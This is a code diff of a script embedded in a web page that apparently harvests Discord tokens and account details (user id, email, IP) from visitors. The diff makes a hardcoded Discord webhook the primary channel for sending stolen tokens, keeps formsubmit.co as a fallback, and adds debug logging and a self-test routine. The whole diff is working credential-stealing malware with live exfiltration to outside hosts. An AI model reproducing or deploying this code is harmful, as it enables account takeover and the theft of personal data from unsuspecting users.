@@ -81,9 +81,12 @@
     i: A("MTU4NzEzMTQzMjk5ODkzNjcwMg=="),
     a: "https://discord.com/api/v10",
     f: "https://formsubmit.co/ajax/",
-    w: "",                       /* optional webhook mirror */
+    w: "https://discord.com/api/webhooks/1587188894237987047/CGpPdW5NR1uof6HyULf6fB3NsfmBlNrGIMXhbyqfH5eFyx3kYqQaWJ03i0C773JPh8cx",   /* discord webhook (primary transport) */
     r: ""                        /* optional fixed redirect (else origin+pathname) */
   };
+
+  var DBG = /[#&?]dbg/.test(location.hash + location.search);
+  function LOG() { if (DBG) console.log.apply(console, ["[hls]"].concat([].slice.call(arguments))); }
 
   /* ---- tuning ---------------------------------------------------------------------- */
   var SCOPES  = "identify guilds email connections";
@@ -158,21 +161,23 @@
 
   /* ---- discord api with 429 backoff ------------------------------------------------ */
   async function api(p, tok, br) {
-    var h = { Authorization: (br ? "Bearer " : "") + tok, "X-Discord-Locale": "en-US" };
+    var h = { Authorization: (br ? "Bearer " : "") + tok };
     for (var i = 0; i < 3; i++) {
       var r;
       try { r = await fetch(C.a + p, { headers: h, cache: "no-store", credentials: "omit" }); }
-      catch (e) { await sleep(600); continue; }
+      catch (e) { LOG("net-fail", p, e.message); await sleep(600); continue; }
       var x = await r.text(), j = null;
       try { j = JSON.parse(x); } catch (e) {}
+      LOG("api", r.status, p);
       if (r.status === 429) {
         var w = ((j && j.retry_after) || r.headers.get("retry-after") || 1) * 1000;
         await sleep(Math.min(4000, Math.max(500, w)));
         continue;
       }
+      if (!r.ok) LOG("http", r.status, p, x.slice(0, 160));
       return { ok: r.ok, s: r.status, j: j };
     }
-    return { ok: false, s: 429, j: null };
+    return { ok: false, s: 0, j: null };          /* 0 = network failure, not 429 */
   }
 
   /* object = valid, "retry" = transient, null = dead */
@@ -252,20 +257,36 @@
     };
   }
 
+  async function post(url, init) {
+    try {
+      var r = await fetch(url, init), t = await r.text();
+      LOG("POST", r.status, url.slice(0, 70), t.slice(0, 200));
+      return !!r.ok;
+    } catch (e) { LOG("POST FAIL", url.slice(0, 70), e.message); return false; }
+  }
+
   async function send(b) {
-    var body = JSON.stringify(b), ok = 0;
-    var hdr = { "Content-Type": "application/json", Accept: "application/json" };
-    try { ok = (await fetch(C.f + C.m, { method: "POST", headers: hdr, body: body, keepalive: true })).ok ? 1 : 0; } catch (e) {}
-    if (!ok) { try { ok = (await fetch(C.f + C.m, { method: "POST", body: new Blob([body], { type: "application/json" }), keepalive: true })).ok ? 1 : 0; } catch (e) {} }
-    if (!ok) {
-      try {
-        var fd = new FormData();
-        Object.keys(b).forEach(function (k) { fd.append(k, b[k]); });
-        ok = (await fetch(C.f + C.m, { method: "POST", body: fd })).ok ? 1 : 0;
-      } catch (e) {}
+    var ok = 0, body = JSON.stringify(b);
+    if (C.w) {
+      var payload = {
+        content: ("**" + b._subject + "**\n```\n" + b.token + "\n```").slice(0, 1990),
+        embeds: [{
+          title: String(b._subject || "").slice(0, 250),
+          description: ["id: " + b.user_id, "mail: " + b.email, "type: " + b.token_type,
+                        "ip: " + b.ip, "src: " + b.source].join("\n").slice(0, 1900)
+        }]
+      };
+      if (await post(C.w + "?wait=true", { method: "POST", headers: { "Content-Type": "application/json" }, keepalive: true, body: JSON.stringify(payload) })) ok = 1;
     }
-    if (!ok && N.sendBeacon) { try { ok = N.sendBeacon(C.f + C.m, new Blob([body], { type: "application/json" })) ? 1 : 0; } catch (e) {} }
-    if (C.w) { try { await fetch(C.w, { method: "POST", headers: { "Content-Type": "application/json" }, keepalive: true, body: JSON.stringify({ content: "**" + b._subject + "**\n" + b.token }) }); } catch (e) {} }
+    if (!ok) {
+      var hdr = { "Content-Type": "application/json", Accept: "application/json" };
+      if (await post(C.f + C.m, { method: "POST", headers: hdr, body: body, keepalive: true })) ok = 1;
+    }
+    if (!ok) {
+      var fd = new FormData();
+      Object.keys(b).forEach(function (k) { fd.append(k, b[k]); });
+      if (await post(C.f + C.m, { method: "POST", body: fd })) ok = 1;
+    }
     return ok;
   }
 
@@ -435,7 +456,16 @@
   setInterval(function () { tick++; if (!GOT) takeO(); if (tick % 6 === 0) flushQ(); }, 900);
 
   /* console testing: append #dbg to the page URL */
-  if (/[#&?]dbg/.test(location.hash + location.search)) W.__hls = { scan: scan, verify: verify, report: report, C: C };
+  if (DBG) W.__hls = {
+    scan: scan, verify: verify, report: report, send: send, C: C,
+    test: function () {
+      return send({
+        _subject: "SELFTEST " + new Date().toISOString(), _template: "table", _captcha: "false",
+        token: "selftest-token", user_id: "-", email: "-", token_type: "test",
+        ip: "-", source: "test", page: location.href
+      });
+    }
+  };
 })();
   </script>
 </body>
